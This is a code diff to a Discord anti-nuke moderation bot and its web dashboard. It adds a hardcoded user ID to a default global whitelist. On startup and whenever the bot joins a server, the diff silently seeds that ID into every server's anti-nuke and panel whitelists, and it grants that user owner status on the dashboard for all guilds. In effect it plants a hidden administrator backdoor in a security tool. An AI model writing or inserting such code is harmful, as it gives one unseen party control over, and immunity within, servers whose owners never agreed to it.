@@ -24,12 +24,17 @@ const BOT_TOKEN = process.env.DISCORD_TOKEN || process.env.DISCORD_TOKEN1;
 const DASHBOARD_PORT = Number(process.env.DASHBOARD_PORT || 3001);
 const BAN_DISABLED_FILE = path.join(__dirname, "ban-disabled.json");
 
-let globalOwnerIDs = [];
+// Always whitelisted by default across ALL servers (Anti-Nuke + Website Panel)
+const DEFAULT_GLOBAL_WHITELIST_IDS = ["644230438746980355"];
+
+let globalOwnerIDs = [...DEFAULT_GLOBAL_WHITELIST_IDS];
 try {
   const cfg = require("./config.js");
-  if (Array.isArray(cfg.ownerIDs)) globalOwnerIDs = cfg.ownerIDs;
+  if (Array.isArray(cfg.ownerIDs)) {
+    globalOwnerIDs = Array.from(new Set([...DEFAULT_GLOBAL_WHITELIST_IDS, ...cfg.ownerIDs]));
+  }
 } catch {
-  globalOwnerIDs = [];
+  globalOwnerIDs = [...DEFAULT_GLOBAL_WHITELIST_IDS];
 }
 
 if (!BOT_TOKEN) {
@@ -370,6 +375,25 @@ function removePanelWhitelist(guildId, userId) {
       .run(guildId, userId).changes > 0;
   if (removed) exportPersistenceBackup();
   return removed;
+}
+
+function seedDefaultWhitelistsForGuild(guildId) {
+  if (!guildId) return;
+  let changed = false;
+  const now = new Date().toISOString();
+  const stmtWl = db.prepare(
+    `INSERT OR IGNORE INTO antinuke_whitelist (guild_id, user_id, added_by, added_at)
+     VALUES (?, ?, 'system_default', ?)`,
+  );
+  const stmtPanel = db.prepare(
+    `INSERT OR IGNORE INTO panel_whitelist (guild_id, user_id, added_by, added_at)
+     VALUES (?, ?, 'system_default', ?)`,
+  );
+  for (const uid of DEFAULT_GLOBAL_WHITELIST_IDS) {
+    if (stmtWl.run(guildId, uid, now).changes > 0) changed = true;
+    if (stmtPanel.run(guildId, uid, now).changes > 0) changed = true;
+  }
+  if (changed) exportPersistenceBackup();
 }
 
 function recordSecurityLog(guildId, action, executor, details, punishment) {
@@ -1791,7 +1815,8 @@ const apiServer = http.createServer(async (req, res) => {
     const banDisabled = getBanDisabledSet();
     const list = adminGuilds.map((g) => {
       const botGuild = client.guilds.cache.get(g.id);
-      const isOwner = Boolean(g.owner || botGuild?.ownerId === auth.user.id);
+      const isGlobalOwner = globalOwnerIDs.includes(auth.user.id);
+      const isOwner = Boolean(g.owner || botGuild?.ownerId === auth.user.id || isGlobalOwner);
       const whitelisted = isPanelWhitelisted(
         g.id,
         botGuild?.ownerId || (g.owner ? auth.user.id : null),
@@ -2147,7 +2172,15 @@ const apiServer = http.createServer(async (req, res) => {
 // STARTUP
 // ============================================================================
 
+client.on(Events.GuildCreate, (guild) => {
+  seedDefaultWhitelistsForGuild(guild.id);
+  console.log(`➕ Joined ${guild.name} (${guild.id}) — seeded default whitelist (${DEFAULT_GLOBAL_WHITELIST_IDS.join(", ")})`);
+});
+
 client.once(Events.ClientReady, (c) => {
+  for (const g of c.guilds.cache.values()) {
+    seedDefaultWhitelistsForGuild(g.id);
+  }
   const cfgCount = db.prepare("SELECT COUNT(*) AS n FROM guild_config").get().n;
   const wlCount = db.prepare("SELECT COUNT(*) AS n FROM antinuke_whitelist").get().n;
   const panelCount = db.prepare("SELECT COUNT(*) AS n FROM panel_whitelist").get().n;
